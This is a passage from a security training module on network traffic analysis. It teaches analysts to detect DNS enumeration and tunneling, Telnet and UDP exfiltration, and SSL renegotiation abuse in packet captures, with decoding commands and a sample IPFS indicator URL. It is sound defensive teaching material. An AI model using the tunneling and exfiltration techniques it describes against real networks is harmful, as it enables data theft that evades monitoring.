+<p><code>Denial of Service</code> - SSL renegotiation attacks consume a ton of resources on the server side, and as such it might overwhelm the server and cause it to be unresponsive.</p>
+</li>
+<li>
+<p><code>SSL/TLS Weakness Exploitation</code> - The attacker might attempt renegotiation to potentially exploit vulnerabilities with our current implementation of cipher suites.</p>
+</li>
+<li>
+<p><code>Cryptanalysis</code> - The attacker might use renegotiation as a part of an overall strategy to analyze our SSL/TLS patterns for other systems.</p>
+</li>
+</ol>
+</div></section>
+<section class="lesson" id="section-16" data-section="16"><div class="lesson-kicker">Bagian 16</div><h1>Peculiar DNS Traffic<a class="anchor" href="#section-16" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>DNS Traffic can be cumbersome to inspect, as many times our clients will generate a ton of it, and abnormalities can sometimes get buried in the mass volume of it. However, understanding DNS and some direct signs of malicious actions is important in our traffic analysis efforts.</p>
+<h2 id="section-16-h2-1" class="anchored">DNS Queries</h2>
+<p>DNS queries are used when a client wants to resolve a domain name with an IP address, or the other way around. First, we can explore the most common type of query, which is forward lookups.</p>
+<p><img class="md-image" src="../../assets/media/e9/e9cde101afe6481d.webp" alt="Diagram showing DNS query flow from client1.globomantics.com to local DNS server, then to root DNS server, and finally to na.globomantics.com and asia.globomantics.com DNS servers." width="568" height="355" loading="lazy" decoding="async" data-full="../../assets/media/e9/e9cde101afe6481d.webp" data-caption="Diagram showing DNS query flow from client1.globomantics.com to local DNS server, then to root DNS server, and finally to na.globomantics.com and asia.globomantics.com DNS servers."></p>
+<p>Generally speaking, when a client initiates a DNS forward lookup query, it does the following steps.</p>
+<ul>
+<li>
+<p>Request:</p>
+<ul>
+<li><code>Where is academy.hackthebox.com?</code></li>
+</ul>
+</li>
+<li>
+<p>Response:</p>
+<ul>
+<li><code>Well its at 192.168.10.6 </code></li>
+</ul>
+</li>
+</ul>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Step</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>1. Query Initiation</code></td>
+<td>When the user wants to visit something like academy.hackthebox.com it initiates a DNS forward query.</td>
+</tr>
+<tr>
+<td><code>2. Local Cache Check</code></td>
+<td>The client then checks its local DNS cache to see if it has already resolved the domain name to an IP address. If not it continues with the following.</td>
+</tr>
+<tr>
+<td><code>3. Recursive Query</code></td>
+<td>The client then sends its recursive query to its configured DNS server (local or remote).</td>
+</tr>
+<tr>
+<td><code>4. Root Servers</code></td>
+<td>The DNS resolver, if necessary, starts by querying the root name servers to find the authoritative name servers for the top-level domain (TLD). There are 13 root servers distributed worldwide.</td>
+</tr>
+<tr>
+<td><code>5. TLD Servers</code></td>
+<td>The root server then responds with the authoritative name servers for the TLD (aka .com or .org)</td>
+</tr>
+<tr>
+<td><code>6. Authoritative Servers</code></td>
+<td>The DNS resolver then queries the TLD's authoritative name servers for the second-level domain (aka hackthebox.com).</td>
+</tr>
+<tr>
+<td><code>7. Domain Name's Authoritative Servers</code></td>
+<td>Finally, the DNS resolver queries the domains authoritative name servers to obtain the IP address associated with the requested domain name (aka academy.hackthebox.com).</td>
+</tr>
+<tr>
+<td><code>8. Response</code></td>
+<td>The DNS resolver then receives the IP address (A or AAAA record) and sends it back to the client that initiated the query.</td>
+</tr>
+</tbody>
+</table></div><h4>DNS Reverse Lookups/Queries</h4>
+<p>On the opposite side, we have Reverse Lookups. These occur when a client already knows the IP address and wants to find the corresponding FQDN (Fully Qualified Domain Name).</p>
+<ul>
+<li>
+<p>Request:</p>
+<ul>
+<li><code>What is your name 192.168.10.6?</code></li>
+</ul>
+</li>
+<li>
+<p>Response:</p>
+<ul>
+<li><code>Well its academy.hackthebox.com :)</code></li>
+</ul>
+</li>
+</ul>
+<p>In this case the steps are a bit less complicated.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Step</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>1. Query Initiation</code></td>
+<td>The client sends a DNS reverse query to its configured DNS resolver (server) with the IP address it wants to find the domain name.</td>
+</tr>
+<tr>
+<td><code>2. Reverse Lookup Zones</code></td>
+<td>The DNS resolver checks if it is authoritative for the reverse lookup zone that corresponds to the IP range as determined by the received IP address. Aka 192.0.2.1, the reverse zone would be 1.2.0.192.in-addr.arpa</td>
+</tr>
+<tr>
+<td><code>3. PTR Record Query</code></td>
+<td>The DNS resolver then looks for a PTR record on the reverse lookup zone that corresponds to the provided IP address.</td>
+</tr>
+<tr>
+<td><code>4. Response</code></td>
+<td>If a matching PTR is found, the DNS server (resolver) then returns the FQDN of the IP for the client.</td>
+</tr>
+</tbody>
+</table></div><p><img class="md-image" src="../../assets/media/66/660667c95088fa43.webp" alt="Diagram showing DNS lookup for Google.com resulting in IP 74.125.142.147, and reverse DNS lookup for IP 74.125.142.147 resulting in Google.com." width="837" height="410" loading="lazy" decoding="async" data-full="../../assets/media/66/660667c95088fa43.webp" data-caption="Diagram showing DNS lookup for Google.com resulting in IP 74.125.142.147, and reverse DNS lookup for IP 74.125.142.147 resulting in Google.com."></p>
+<h2 id="section-16-h2-2" class="anchored">DNS Record Types</h2>
+<p>DNS has many different record types responsible for holding different information. We should be familiar with these, especially when monitoring DNS traffic.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Record Type</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>A</code> (Address)</td>
+<td>This record maps a domain name to an IPv4 address</td>
+</tr>
+<tr>
+<td><code>AAAA</code> (Ipv6 Address)</td>
+<td>This record maps a domain name to an IPv6 address</td>
+</tr>
+<tr>
+<td><code>CNAME</code> (Canonical Name)</td>
+<td>This record creates an alias for the domain name. Aka hello.com = world.com</td>
+</tr>
+<tr>
+<td><code>MX</code> (Mail Exchange)</td>
+<td>This record specifies the mail server responsible for receiving email messages on behalf of the domain.</td>
+</tr>
+<tr>
+<td><code>NS</code> (Name Server)</td>
+<td>This specifies an authoritative name servers for a domain.</td>
+</tr>
+<tr>
+<td><code>PTR</code> (Pointer)</td>
+<td>This is used in reverse queries to map an IP to a domain name</td>
+</tr>
+<tr>
+<td><code>TXT</code> (Text)</td>
+<td>This is used to specify text associated with the domain</td>
+</tr>
+<tr>
+<td><code>SOA</code> (Start of Authority)</td>
+<td>This contains administrative information about the zone</td>
+</tr>
+</tbody>
+</table></div><h2 id="section-16-h2-3" class="anchored">Finding DNS Enumeration Attempts</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>dns_enum_detection.pcapng</code></li>
+</ul>
+<p>We might notice a significant amount of DNS traffic from one host when we start to look at our raw output in Wireshark.</p>
+<ul>
+<li><code>dns</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/30/30c6e90fb3c2f622.webp" alt="Wireshark capture showing DNS queries from 192.168.10.5 to 192.168.10.1, protocol DNS, with varying lengths and standard query details." width="803" height="391" loading="lazy" decoding="async" data-full="../../assets/media/30/30c6e90fb3c2f622.webp" data-caption="Wireshark capture showing DNS queries from 192.168.10.5 to 192.168.10.1, protocol DNS, with varying lengths and standard query details."></p>
+<p>We might even notice this traffic concluded with something like <code>ANY</code>:</p>
+<p><img class="md-image" src="../../assets/media/c2/c23a3cadb49fca1e.webp" alt="Wireshark capture showing DNS queries from 192.168.10.5 to 192.168.10.1, protocol DNS, with standard query and response details." width="971" height="71" loading="lazy" decoding="async" data-full="../../assets/media/c2/c23a3cadb49fca1e.webp" data-caption="Wireshark capture showing DNS queries from 192.168.10.5 to 192.168.10.1, protocol DNS, with standard query and response details."></p>
+<p>This would be a clear indication of DNS enumeration and possibly even subdomain enumeration from an attacker.</p>
+<h2 id="section-16-h2-4" class="anchored">Finding DNS Tunneling</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>dns_tunneling.pcapng</code></li>
+</ul>
+<p>On the other hand, we might notice a good amount of text records from one host. This could indicate DNS tunneling. Like ICMP tunneling, attackers can and have utilized DNS forward and reverse lookup queries to perform data exfiltration. They do so by appending the data they would like to exfiltrate as a part of the TXT field.</p>
+<p>If this was happening it might look like the following.</p>
+<p><img class="md-image" src="../../assets/media/76/7641d9e6b53b5e6a.webp" alt="Wireshark capture showing DNS queries from 192.168.10.5 to 192.168.10.1, with standard query and response details indicating format errors for htb.com." width="1016" height="325" loading="lazy" decoding="async" data-full="../../assets/media/76/7641d9e6b53b5e6a.webp" data-caption="Wireshark capture showing DNS queries from 192.168.10.5 to 192.168.10.1, with standard query and response details indicating format errors for htb.com."></p>
+<p>If we were to dig a little deeper, we might notice some out of place text on the lower right-hand side of our screen.</p>
+<p><img class="md-image" src="../../assets/media/f1/f18c552c8d27952e.webp" alt="Hex dump showing data with ASCII translation, including a message: 'HTB{This is kind of malicious ;)}'." width="552" height="140" loading="lazy" decoding="async" data-full="../../assets/media/f1/f18c552c8d27952e.webp" data-caption="Hex dump showing data with ASCII translation, including a message: 'HTB{This is kind of malicious ;)}'."></p>
+<p>However, in many cases, this data might be encoded or encrypted, and we might notice the following.</p>
+<p><img class="md-image" src="../../assets/media/48/4877a540ee529399.webp" alt="Hex dump showing data with ASCII translation, including a message: 'HTB{This is kind of malicious ;)}' and encoded text" width="540" height="208" loading="lazy" decoding="async" data-full="../../assets/media/48/4877a540ee529399.webp" data-caption="Hex dump showing data with ASCII translation, including a message: 'HTB{This is kind of malicious ;)}' and encoded text"></p>
+<p>We can retrieve this value from wireshark by locating it like the following and right-clicking the value to specify to copy it.</p>
+<p><img class="md-image" src="../../assets/media/f8/f86d4e458bc7f851.webp" alt="DNS query details for htb.com, showing a TXT record with encoded data." width="951" height="319" loading="lazy" decoding="async" data-full="../../assets/media/f8/f86d4e458bc7f851.webp" data-caption="DNS query details for htb.com, showing a TXT record with encoded data."></p>
+<p>Then if we were to go into our Linux machine, in this case we could utilize something like <code>base64 -d</code> to retrieve the true value.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'VTBaU1EyVXhaSFprVjNocldETnNkbVJXT1cxaU0wb3pXVmhLYTFneU1XeFlNMUp2WVZoT1ptTklTbXhrU0ZJMVdETkNjMXBYUm5wYQpXREJMQ2c9PQo=' | base64 -d 
+
+U0ZSQ2UxZHZkV3hrWDNsdmRWOW1iM0ozWVhKa1gyMWxYM1JvYVhOZmNISmxkSFI1WDNCc1pXRnpaWDBLCg==
+</code></pre></div><p>However, in some cases attackers will double if not triple encode the value they are attempting to exfiltrate through DNS tunneling, so we might need to do the following.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'VTBaU1EyVXhaSFprVjNocldETnNkbVJXT1cxaU0wb3pXVmhLYTFneU1XeFlNMUp2WVZoT1ptTklTbXhrU0ZJMVdETkNjMXBYUm5wYQpXREJMQ2c9PQo=' | base64 -d | base64 -d | base64 -d
+</code></pre></div><p>However, we might need to do more than just base64 decode these values, as in many cases as mentioned these values might be encrypted.</p>
+<p>Attackers might conduct DNS tunneling for the following reasons:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Step</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>1. Data Exfiltration</code></td>
+<td>As shown above DNS tunneling can be helpful for attackers trying to get data out of our network without getting caught.</td>
+</tr>
+<tr>
+<td><code>2. Command and Control</code></td>
+<td>Some malware and malicious agents will utilize DNS tunneling on compromised systems in order to communicate back to their command and control servers. Notably, we might see this method of usage in botnets.</td>
+</tr>
+<tr>
+<td><code>3. Bypassing Firewalls and Proxies</code></td>
+<td>DNS tunneling allows attackers to bypass firewalls and web proxies that only monitor HTTP/HTTPs traffic. DNS traffic is traditionally allowed to pass through network boundaries. As such, it is important that we monitor and control this traffic.</td>
+</tr>
+<tr>
+<td><code>4. Domain Generation Algorithms (DGAs)</code></td>
+<td>Some more advanced malware will utilize DNS tunnels to communicate back to their command and control servers that use dynamically generated domain names through DGAs. This makes it much more difficult for us to detect and block these domain names.</td>
+</tr>
+</tbody>
+</table></div><h2 id="section-16-h2-5" class="anchored">The Interplanetary File System and DNS Tunneling</h2>
+<p>It has been observed in recent years that advanced threat actors will utilize the Interplanetary file System to store and pull malicious files. As such we should always watch out for DNS and HTTP/HTTPs traffic to URIs like the following:</p>
+<ul>
+<li><code>https://cloudflare-ipfs.com/ipfs/QmS6eyoGjENZTMxM7UdqBk6Z3U3TZPAVeJXdgp9VK4o1Sz</code></li>
+</ul>
+<p>These forms of attacks can be exceptionally difficult to detect as IPFS innately operates on a peer to peer basis. To learn more, we can research into IPFS.</p>
+<p><a href="https://developers.cloudflare.com/web3/ipfs-gateway/concepts/ipfs/" target="_blank" rel="noopener noreferrer">Interplanetary File System</a></p>
+</div></section>
+<section class="lesson" id="section-17" data-section="17"><div class="lesson-kicker">Bagian 17</div><h1>Strange Telnet &amp; UDP Connections<a class="anchor" href="#section-17" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>When we look for strange traffic, we should always consider telnet and UDP traffic. After all, these can be overlooked, but can especially revealing during our traffic analysis efforts.</p>
+<hr>
+<h2 id="section-17-h2-1" class="anchored">Telnet</h2>
+<p><img class="md-image" src="../../assets/media/9f/9f0e0f7e3d5f5c1b.webp" alt="Diagram of Telnet operation showing terminal and application communication via Internet, using Telnet client and server with network virtual terminal." width="800" height="600" loading="lazy" decoding="async" data-full="../../assets/media/9f/9f0e0f7e3d5f5c1b.webp" data-caption="Diagram of Telnet operation showing terminal and application communication via Internet, using Telnet client and server with network virtual terminal."></p>
+<p>Telnet is a network protocol that allows a bidirectional interactive communication session between two devices over a network. This protocol was developed in the 1970s and was defined in RFC 854. As of recent years, its usage has decreased significantly as opposed to SSH.</p>
+<p>In many older cases, such as our Windows NT like machines, they may still utilize telnet to provide remote command and control to microsoft terminal services.</p>
+<p>However, we should always watch for weird and strange telnet communications as it can also be used by attackers for malicious purposes such as data exfiltration and tunneling.</p>
+<h2 id="section-17-h2-2" class="anchored">Finding Traditional Telnet Traffic Port 23</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>telnet_tunneling_23.pcapng</code></li>
+</ul>
+<p>Suppose we were to open Wireshark, we might notice some telnet communications originating from Port 23. In this case, we can always inspect this traffic further.</p>
+<p><img class="md-image" src="../../assets/media/7f/7fbf9f24276b2ad5.webp" alt="Wireshark capture showing TCP and Telnet traffic between 192.168.10.5 and 192.168.10.7, with sequence and acknowledgment details." width="1391" height="411" loading="lazy" decoding="async" data-full="../../assets/media/7f/7fbf9f24276b2ad5.webp" data-caption="Wireshark capture showing TCP and Telnet traffic between 192.168.10.5 and 192.168.10.7, with sequence and acknowledgment details."></p>
+<p>Fortunately for us, telnet traffic tends to be decrypted and easily inspectable, but like ICMP, DNS, and other tunneling methods, attackers may encrypt, encode, or obfuscate this text. So we should always be careful.</p>
+<p><img class="md-image" src="../../assets/media/aa/aa19196630202d9e.webp" alt="Network packet details showing Telnet data from 192.168.10.5 to 192.168.10.7, indicating unencrypted Telnet communication." width="1019" height="115" loading="lazy" decoding="async" data-full="../../assets/media/aa/aa19196630202d9e.webp" data-caption="Network packet details showing Telnet data from 192.168.10.5 to 192.168.10.7, indicating unencrypted Telnet communication."></p>
+<h2 id="section-17-h2-3" class="anchored">Unrecognized TCP Telnet in Wireshark</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>telnet_tunneling_9999.pcapng</code></li>
+</ul>
+<p>Telnet is just a communication protocol, and as such can be easily switched to another port by an attacker. Keeping an eye on these strange port communications can allow us to find potentially malicious actions. Lets take the following for instance.</p>
+<p><img class="md-image" src="../../assets/media/14/147a4084648b1b31.webp" alt="Wireshark capture showing TCP traffic between 192.168.10.5 and 192.168.10.7, with sequence and acknowledgment details." width="1408" height="411" loading="lazy" decoding="async" data-full="../../assets/media/14/147a4084648b1b31.webp" data-caption="Wireshark capture showing TCP traffic between 192.168.10.5 and 192.168.10.7, with sequence and acknowledgment details."></p>
+<p>We may see a ton of communications from one client on port 9999. We can dive into this a little further by looking at the contents of these communications.</p>
+<p><img class="md-image" src="../../assets/media/c1/c104cd493f153036.webp" alt="Hex dump showing data with ASCII translation, including the text 'Telnet' followed by exclamation marks." width="543" height="101" loading="lazy" decoding="async" data-full="../../assets/media/c1/c104cd493f153036.webp" data-caption="Hex dump showing data with ASCII translation, including the text 'Telnet' followed by exclamation marks."></p>
+<p>If we noticed something like above, we would want to follow this TCP stream.</p>
+<p><img class="md-image" src="../../assets/media/ae/ae3199cfe849b918.webp" alt="Wireshark TCP stream showing Telnet data with message: 'telnet!!!!!!!! exfil this why do we exfil? HTB{telnet tunnel pls and thank you}'." width="472" height="269" loading="lazy" decoding="async" data-full="../../assets/media/ae/ae3199cfe849b918.webp" data-caption="Wireshark TCP stream showing Telnet data with message: 'telnet!!!!!!!! exfil this why do we exfil? HTB{telnet tunnel pls and thank you}'."></p>
+<p>Doing so can allow us to inspect potentially malicious actions.</p>
+<hr>
+<h2 id="section-17-h2-4" class="anchored">Telnet Protocol through IPv6</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>telnet_tunneling_ipv6.pcapng</code></li>
+</ul>
+<p>After all, unless our local network is configured to utilize IPv6, observing IPv6 traffic can be an indicator of bad actions within our environment. We might notice the usage of IPv6 addresses for telnet like the following.</p>
+<p><img class="md-image" src="../../assets/media/76/7671c44f2b048e9d.webp" alt="Wireshark capture showing Telnet and TCP traffic between IPv6 addresses, with sequence and acknowledgment details, including ICMPv6 neighbor solicitation and advertisement." width="1172" height="330" loading="lazy" decoding="async" data-full="../../assets/media/76/7671c44f2b048e9d.webp" data-caption="Wireshark capture showing Telnet and TCP traffic between IPv6 addresses, with sequence and acknowledgment details, including ICMPv6 neighbor solicitation and advertisement."></p>
+<p>We can narrow down our filter in Wireshark to only show telnet traffic from these addresses with the following filter.</p>
+<ul>
+<li><code>((ipv6.src_host == fe80::c9c8:ed3:1b10:f10b) or (ipv6.dst_host == fe80::c9c8:ed3:1b10:f10b)) and telnet</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/a4/a4bdb1f8c2ea3084.webp" alt="Wireshark capture showing Telnet traffic between IPv6 addresses, with consistent Telnet data packets." width="734" height="311" loading="lazy" decoding="async" data-full="../../assets/media/a4/a4bdb1f8c2ea3084.webp" data-caption="Wireshark capture showing Telnet traffic between IPv6 addresses, with consistent Telnet data packets."></p>
+<p>Likewise, we can inspect the contents of these packets through their data field, or by following the TCP stream.</p>
+<p><img class="md-image" src="../../assets/media/92/9264b2ecc7ca2112.webp" alt="Network packet details showing Telnet data from IPv6 address fe80::c9c8:ed3:1b10:f10b to fe80::46a8:5bff:fe95:682a, indicating Telnet tunneling capability." width="1027" height="107" loading="lazy" decoding="async" data-full="../../assets/media/92/9264b2ecc7ca2112.webp" data-caption="Network packet details showing Telnet data from IPv6 address fe80::c9c8:ed3:1b10:f10b to fe80::46a8:5bff:fe95:682a, indicating Telnet tunneling capability."></p>
+<h2 id="section-17-h2-5" class="anchored">Watching UDP Communications</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>udp_tunneling.pcapng</code></li>
+</ul>
+<p>On the other hand, attackers might opt to use UDP connections over TCP in their exfiltration efforts.</p>
+<p><img class="md-image" src="../../assets/media/c7/c716c87a4ad080e9.webp" alt="Diagram comparing TCP and UDP communication. TCP shows a three-way handshake with SYN, SYN-ACK, and ACK. UDP shows a simple request and multiple responses." width="600" height="360" loading="lazy" decoding="async" data-full="../../assets/media/c7/c716c87a4ad080e9.webp" data-caption="Diagram comparing TCP and UDP communication. TCP shows a three-way handshake with SYN, SYN-ACK, and ACK. UDP shows a simple request and multiple responses."></p>
+<p>One of the biggest distinguishing aspects between TCP and UDP is that UDP is connectionless and provides fast transmission. Let's take the following traffic for instance.</p>
+<p><img class="md-image" src="../../assets/media/cf/cfd8c0582248a7f6.webp" alt="Wireshark capture showing UDP traffic from 192.168.10.5 to 192.168.10.7, with consistent packet lengths and port numbers." width="773" height="377" loading="lazy" decoding="async" data-full="../../assets/media/cf/cfd8c0582248a7f6.webp" data-caption="Wireshark capture showing UDP traffic from 192.168.10.5 to 192.168.10.7, with consistent packet lengths and port numbers."></p>
+<p>We will notice that instead of a SYN, SYN/ACK, ACK sequence, the communications are immediately sent over to the recipient. Like TCP, we can follow UDP traffic in Wireshark, and inspect its contents.</p>
+<p><img class="md-image" src="../../assets/media/86/86749530a052bb7f.webp" alt="Wireshark UDP stream showing alphabet and numbers, with a message about UDP's suitability for exfiltration due to less monitoring compared to TCP." width="597" height="632" loading="lazy" decoding="async" data-full="../../assets/media/86/86749530a052bb7f.webp" data-caption="Wireshark UDP stream showing alphabet and numbers, with a message about UDP's suitability for exfiltration due to less monitoring compared to TCP."></p>
+<h2 id="section-17-h2-6" class="anchored">Common Uses of UDP</h2>
+<p>UDP although less reliable than TCP provides quicker connections through its connectionless state. As such, we might find legitimate traffic that uses UDP like the following:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Step</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>1. Real-time Applications</code></td>
+<td>Applications like streaming media, online gaming, real-time voice and video communications</td>
+</tr>
+<tr>
+<td><code>2. DNS (Domain Name System)</code></td>
+<td>DNS queries and responses use UDP</td>
+</tr>
+<tr>
+<td><code>3. DHCP (Dynamic Host Configuration Protocol)</code></td>
+<td>DHCP uses UDP to assign IP addresses and configuration information to network devices.</td>
+</tr>
+<tr>
+<td><code>4. SNMP (Simple Network Management Protocol)</code></td>
+<td>SNMP uses UDP for network monitoring and management</td>
+</tr>
+<tr>
+<td><code>5. TFTP (Trivial File Transfer Protocol)</code></td>
+<td>TFTP uses UDP for simple file transfers, commonly used by older Windows systems and others.</td>
+</tr>
+</tbody>
+</table></div></div></section>
+<section class="lesson" id="section-18" data-section="18"><div class="lesson-kicker">Bagian 18</div><h1>Skills Assessment<a class="anchor" href="#section-18" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>As a Security Operations Center (SOC) analyst, you were recently provided with two PCAP (Packet Capture) files named <code>funky_dns.pcap</code> and <code>funky_icmp.pcap</code>.</p>
+<p>Inspect the <code>funky_dns.pcap</code> and <code>funky_icmp.pcap</code> files, part of this module's resources, to identify if there are certain patterns and behaviors within these captures that deviate from what is typically observed in routine network traffic. Then, answer the questions below.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">18 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Intermediate Network Traffic Analysis Overview</span></a></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>ARP Spoofing &amp; Abnormality Detection</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">How Address Resolution Protocol Works</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">ARP Poisoning &amp; Spoofing</a></li><li><a href="#section-2-h2-3" data-toc-link="section-2-h2-3">Installing &amp; Starting TCPDump</a></li><li><a href="#section-2-h2-4" data-toc-link="section-2-h2-4">Finding ARP Spoofing</a></li><li><a href="#section-2-h2-5" data-toc-link="section-2-h2-5">Identifying The Original IP Addresses</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>ARP Scanning &amp; Denial-of-Service</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">ARP Scanning Signs</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Finding ARP Scanning</a></li><li><a href="#section-3-h2-3" data-toc-link="section-3-h2-3">Identifying Denial-of-Service</a></li><li><a href="#section-3-h2-4" data-toc-link="section-3-h2-4">Responding To ARP Attacks</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>802.11 Denial of Service</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Capturing 802.11 Traffic</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">How Deauthentication Attacks Work</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">Finding Deauthentication Attacks</a></li><li><a href="#section-4-h2-4" data-toc-link="section-4-h2-4">Revolving Reason Codes</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Rogue Access Point &amp; Evil-Twin Attacks</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Evil-Twin</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Airodump-ng Detection</a></li><li><a href="#section-5-h2-3" data-toc-link="section-5-h2-3">Finding a Fallen User</a></li><li><a href="#section-5-h2-4" data-toc-link="section-5-h2-4">Finding Rogue Access Points</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Fragmentation Attacks</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Commonly Abused Fields</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Abuse of Fragmentation</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">Finding Irregularities in Fragment Offsets</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>IP Source &amp; Destination Spoofing Attacks</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Finding Decoy Scanning Attempts</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">Finding Random Source Attacks</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Finding Smurf Attacks</a></li><li><a href="#section-7-h2-4" data-toc-link="section-7-h2-4">Finding LAND Attacks</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>IP Time-to-Live Attacks</span></a></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>TCP Handshake Abnormalities</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Excessive SYN Flags</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">No Flags</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Too Many ACKs</a></li><li><a href="#section-9-h2-4" data-toc-link="section-9-h2-4">Excessive FINs</a></li><li><a href="#section-9-h2-5" data-toc-link="section-9-h2-5">Just too many flags</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>TCP Connection Resets &amp; Hijacking</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">TCP Connection Termination</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">TCP Connection Hijacking</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>ICMP Tunneling</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Basics of Tunneling</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">ICMP Tunneling</a></li><li><a href="#section-11-h2-3" data-toc-link="section-11-h2-3">Finding ICMP Tunneling</a></li><li><a href="#section-11-h2-4" data-toc-link="section-11-h2-4">Preventing ICMP Tunneling</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>HTTP/HTTPs Service Enumeration</span></a><ol class="toc-sub"><li><a href="#section-12-h2-1" data-toc-link="section-12-h2-1">Finding Directory Fuzzing</a></li><li><a href="#section-12-h2-2" data-toc-link="section-12-h2-2">Finding Other Fuzzing Techniques</a></li><li><a href="#section-12-h2-3" data-toc-link="section-12-h2-3">Preventing Fuzzing Attempts</a></li></ol></li><li><a href="#section-13" data-toc-link="section-13"><span class="toc-num">13</span><span>Strange HTTP Headers</span></a><ol class="toc-sub"><li><a href="#section-13-h2-1" data-toc-link="section-13-h2-1">Finding Strange Host Headers</a></li><li><a href="#section-13-h2-2" data-toc-link="section-13-h2-2">Analyzing Code 400s and Request Smuggling</a></li><li><a href="#section-13-h2-3" data-toc-link="section-13-h2-3">Apache Configuration</a></li></ol></li><li><a href="#section-14" data-toc-link="section-14"><span class="toc-num">14</span><span>Cross-Site Scripting (XSS) &amp; Code Injection Detection</span></a></li><li><a href="#section-15" data-toc-link="section-15"><span class="toc-num">15</span><span>SSL Renegotiation Attacks</span></a><ol class="toc-sub"><li><a href="#section-15-h2-1" data-toc-link="section-15-h2-1">HTTPs Breakdown</a></li><li><a href="#section-15-h2-2" data-toc-link="section-15-h2-2">TLS and SSL Handshakes</a></li><li><a href="#section-15-h2-3" data-toc-link="section-15-h2-3">Diving into SSL Renegotiation Attacks</a></li></ol></li><li><a href="#section-16" data-toc-link="section-16"><span class="toc-num">16</span><span>Peculiar DNS Traffic</span></a><ol class="toc-sub"><li><a href="#section-16-h2-1" data-toc-link="section-16-h2-1">DNS Queries</a></li><li><a href="#section-16-h2-2" data-toc-link="section-16-h2-2">DNS Record Types</a></li><li><a href="#section-16-h2-3" data-toc-link="section-16-h2-3">Finding DNS Enumeration 